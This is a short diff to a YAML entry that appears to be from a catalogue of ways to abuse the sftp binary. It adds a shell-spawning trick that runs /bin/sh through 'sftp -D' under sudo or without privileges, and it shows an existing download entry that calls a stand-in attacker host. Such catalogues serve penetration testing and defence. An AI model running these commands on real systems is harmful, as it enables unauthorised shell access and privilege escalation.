@@ -1,5 +1,13 @@
 ---
 functions:
+  command:
+  - code: |-
+      echo /bin/sh >/path/to/temp-file
+      chmod +x /path/to/temp-file
+      sftp -D /path/to/temp-file x
+    contexts:
+      sudo:
+      unprivileged:
   download:
   - code: |-
       sftp user@attacker.com
